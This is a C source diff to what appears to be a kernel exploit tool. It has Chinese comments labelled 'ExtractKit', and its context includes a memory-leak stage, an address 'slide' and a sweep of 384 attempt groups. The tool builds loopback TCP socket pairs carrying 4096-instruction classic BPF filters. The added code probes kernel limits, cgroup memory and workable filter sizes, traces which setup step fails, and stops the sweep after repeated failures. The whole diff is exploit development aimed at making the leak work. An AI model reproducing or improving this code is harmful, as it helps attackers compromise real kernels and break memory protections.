@@ -223,16 +223,22 @@ static struct sock_filter insn(uint16_t code, uint8_t jt, uint8_t jf,
 
 /* ---------------------------------------------------------- socket utils */
 
-static int attach_filter(int fd, const struct sock_filter *prog)
+static int attach_filter_n(int fd, const struct sock_filter *prog,
+                           unsigned int len)
 {
     struct sock_fprog fp = {
-        .len = BPF_MAXINSNS,
+        .len = (unsigned short)len,
         .filter = (struct sock_filter *)(uintptr_t)prog,
     };
 
     return setsockopt(fd, SOL_SOCKET, SO_ATTACH_FILTER, &fp, sizeof(fp)) == 0
                ? 0
                : errno;
+}
+
+static int attach_filter(int fd, const struct sock_filter *prog)
+{
+    return attach_filter_n(fd, prog, BPF_MAXINSNS);
 }
 
 static int detach_filter(int fd)
@@ -243,6 +249,145 @@ static int detach_filter(int fd)
                       sizeof(zero)) == 0
                ? 0
                : errno;
+}
+
+/*
+ * 9.684（ExtractKit）: 建连与挂过滤器的每一步都记下名字。失败时只打 strerror
+ * 分不清是「socket 建不出来」还是「4096 指令的 classic BPF 挂不上」，而本机
+ * （6.6.118）Stage A 384 组全部 ENOMEM。开跑前先做一次自检，把这两条分开。
+ */
+static const char *g_step = "?";
+static unsigned int g_aux_fail;
+static int g_last_aux_err;
+#define AUX_FAIL_LIMIT 16U
+
+static int read_long_file(const char *path)
+{
+    char buf[64];
+    FILE *f = fopen(path, "r");
+    long v;
+
+    if (f == NULL)
+        return -1;
+    if (fgets(buf, sizeof(buf), f) == NULL) {
+        fclose(f);
+        return -1;
+    }
+    fclose(f);
+    v = strtol(buf, NULL, 10);
+    return (int)v;
+}
+
+static long rlim_cur(int res)
+{
+    struct rlimit rl;
+
+    return getrlimit(res, &rl) == 0 ? (long)rl.rlim_cur : -1;
+}
+
+static void probe_cgroup(void)
+{
+    char buf[256], *path = NULL;
+    FILE *f = fopen("/proc/self/cgroup", "r");
+
+    if (f == NULL) {
+        printf("[*] cgroup: unreadable\n");
+        return;
+    }
+    while (fgets(buf, sizeof(buf), f) != NULL) {
+        char *nl = strchr(buf, '\n');
+        char *sep = strstr(buf, "::");
+
+        if (nl != NULL)
+            *nl = 0;
+        printf("[*] cgroup: %s\n", buf);
+        if (path == NULL && sep != NULL)
+            path = strdup(sep + 2);
+    }
+    fclose(f);
+    if (path != NULL) {
+        char p[512];
+
+        snprintf(p, sizeof(p), "/sys/fs/cgroup%s/memory.current", path);
+        printf("[*] mem current=%d", read_long_file(p));
+        snprintf(p, sizeof(p), "/sys/fs/cgroup%s/memory.max", path);
+        printf(" max=%d\n", read_long_file(p));
+        free(path);
+    }
+}
+
+/* 合成一条 N 指令、语义合法的过滤器：用来找出「多长的过滤器还能挂上」。
+ * 交错跳转/包读取都不需要，只要 verifier 通过。 */
+static int probe_filter_size(unsigned int n, unsigned int *errno_out)
+{
+    struct sock_filter *prog = calloc(n, sizeof(*prog));
+    unsigned int i;
+    int fd, err;
+
+    if (prog == NULL)
+        return -1;
+    for (i = 0; i + 1 < n; i++)
+        prog[i] = insn(BPF_ALU | BPF_ADD | BPF_K, 0, 0, 0);
+    prog[n - 1] = insn(BPF_RET | BPF_K, 0, 0, 0xffffffffU);
+    fd = socket(AF_INET, SOCK_STREAM | SOCK_NONBLOCK | SOCK_CLOEXEC, 0);
+    if (fd < 0) {
+        err = errno;
+        free(prog);
+        *errno_out = (unsigned int)err;
+        return -1;
+    }
+    err = attach_filter_n(fd, prog, n);
+    close(fd);
+    free(prog);
+    *errno_out = (unsigned int)err;
+    return 0;
+}
+
+static void probe_env(const struct sock_filter *big)
+{
+    static struct sock_filter ret1[1] = { { BPF_RET | BPF_K, 0, 0, 0xffffffffU } };
+    int fd, e_af = 0, e_ret1 = 0, e_big = 0;
+
+    fd = socket(AF_INET, SOCK_STREAM | SOCK_NONBLOCK | SOCK_CLOEXEC, 0);
+    if (fd < 0) {
+        e_af = errno;
+    } else {
+        e_ret1 = attach_filter_n(fd, ret1, 1);
+        close(fd);
+    }
+    fd = socket(AF_INET, SOCK_STREAM | SOCK_NONBLOCK | SOCK_CLOEXEC, 0);
+    if (fd < 0) {
+        e_big = errno;
+    } else {
+        e_big = attach_filter_n(fd, big, BPF_MAXINSNS);
+        close(fd);
+    }
+    printf("[*] probe af_inet=%d filter1=%d filter4096=%d\n", e_af, e_ret1,
+           e_big);
+    {
+        static const unsigned int ladder[4] = { 64, 512, 2048, 4096 };
+        unsigned int l;
+
+        printf("[*] filter ladder:");
+        for (l = 0; l < 4; l++) {
+            unsigned int e = 0;
+
+            if (probe_filter_size(ladder[l], &e) != 0)
+                printf(" %u=alloc_fail", ladder[l]);
+            else
+                printf(" %u=%u", ladder[l], e);
+        }
+        printf("\n");
+    }
+    printf("[*] limits nofile=%ld as=%ld memlock=%ld nproc=%ld optmem=%d"
+           " rmem_max=%d somaxconn=%d jit_limit=%d\n",
+           rlim_cur(RLIMIT_NOFILE), rlim_cur(RLIMIT_AS),
+           rlim_cur(RLIMIT_MEMLOCK), rlim_cur(RLIMIT_NPROC),
+           read_long_file("/proc/sys/net/core/optmem_max"),
+           read_long_file("/proc/sys/net/core/rmem_max"),
+           read_long_file("/proc/sys/net/core/somaxconn"),
+           read_long_file("/proc/sys/net/core/bpf_jit_limit"));
+    probe_cgroup();
 }
 
 static int send_exact_once(int fd, const void *data, size_t len)
@@ -349,18 +494,26 @@ static int make_v4_listener(struct sockaddr_in *out)
     socklen_t len = sizeof(addr);
     int fd, one = 1;
 
+    g_step = "v4.socket";
     fd = socket(AF_INET, SOCK_STREAM | SOCK_NONBLOCK | SOCK_CLOEXEC, 0);
     if (fd < 0)
         return -errno;
-    if (setsockopt(fd, SOL_SOCKET, SO_REUSEADDR, &one, sizeof(one)) != 0 ||
-        setsockopt(fd, IPPROTO_TCP, TCP_NODELAY, &one, sizeof(one)) != 0)
+    g_step = "v4.reuseaddr";
+    if (setsockopt(fd, SOL_SOCKET, SO_REUSEADDR, &one, sizeof(one)) != 0)
+        goto fail;
+    g_step = "v4.nodelay";
+    if (setsockopt(fd, IPPROTO_TCP, TCP_NODELAY, &one, sizeof(one)) != 0)
         goto fail;
     memset(&addr, 0, sizeof(addr));
     addr.sin_family = AF_INET;
     addr.sin_addr.s_addr = htonl(INADDR_LOOPBACK);
-    if (bind(fd, (struct sockaddr *)&addr, sizeof(addr)) != 0 ||
-        listen(fd, 64) != 0)
+    g_step = "v4.bind";
+    if (bind(fd, (struct sockaddr *)&addr, sizeof(addr)) != 0)
         goto fail;
+    g_step = "v4.listen";
+    if (listen(fd, 64) != 0)
+        goto fail;
+    g_step = "v4.getsockname";
     if (getsockname(fd, (struct sockaddr *)out, &len) != 0)
         goto fail;
     return fd;
@@ -388,27 +541,33 @@ static int make_aux_pair(const struct sock_filter *filter, struct tcp_pair *p)
     listener = make_v4_listener(&addr);
     if (listener < 0)
         return -listener;
+    g_step = "aux.tx.socket";
     p->tx = socket(AF_INET, SOCK_STREAM | SOCK_NONBLOCK | SOCK_CLOEXEC, 0);
     if (p->tx < 0) {
         err = errno;
         goto fail;
     }
+    g_step = "aux.tx.nodelay";
     err = set_int_opt(p->tx, IPPROTO_TCP, TCP_NODELAY, 1);
     if (err)
         goto fail;
+    g_step = "aux.tx.connect";
     err = connect_wait(p->tx, (struct sockaddr *)&addr, sizeof(addr),
                        after_ms(CONNECT_TIMEOUT_MS));
     if (err)
         goto fail;
+    g_step = "aux.tx.accept";
     accepted = accept_wait(listener, after_ms(CONNECT_TIMEOUT_MS));
     if (accepted < 0) {
         err = -accepted;
         goto fail;
     }
     p->rx = accepted;
+    g_step = "aux.rx.nodelay";
     err = set_int_opt(p->rx, IPPROTO_TCP, TCP_NODELAY, 1);
     if (err)
         goto fail;
+    g_step = "aux.rx.filter";
     err = attach_filter(p->rx, filter);
     if (err)
         goto fail;
@@ -1384,9 +1543,13 @@ static bool run_leak_stage(struct leak_stage *st, unsigned int stage_index,
 
     err = make_aux_pair(filter, &st->aux);
     if (err) {
-        fprintf(stderr, "[!] leak aux pair: %s\n", strerror(err));
+        g_last_aux_err = err;
+        g_aux_fail++;
+        fprintf(stderr, "[!] leak aux pair: %s: %s (errno=%d)\n", g_step,
+                strerror(err), err);
         return false;
     }
+    g_aux_fail = 0;
     t_err = pthread_create(&st->aux_tid, NULL, aux_thread, &st->arg);
     if (t_err) {
         fprintf(stderr, "[!] aux thread: %s\n", strerror(t_err));
@@ -1722,6 +1885,7 @@ int main(int argc, char **argv)
         fprintf(stderr, "[-] filter build failed\n");
         return 1;
     }
+    probe_env(filter);
     if (resolve_manager() != 0)
         sb_log("[*] manager resolve failed pkg=%s\n", g_mgr_pkg);
 
@@ -1786,6 +1950,14 @@ int main(int argc, char **argv)
                            },
                            filter, oc, mc, vc, qc, &slide)) {
             leaked = true;
+            break;
+        }
+        /* 9.684（ExtractKit）: 建连前置失败是确定性的，连续 16 组都建不出来
+         * 就没必要把 384 组跑完，直接收敛成一条结论。 */
+        if (g_aux_fail >= AUX_FAIL_LIMIT) {
+            printf("[!] aux pair failing at %s (errno=%d, %u in a row);"
+                   " stop sweep after %u tries\n",
+                   g_step, g_last_aux_err, g_aux_fail, i + 1U);
             break;
         }
     }
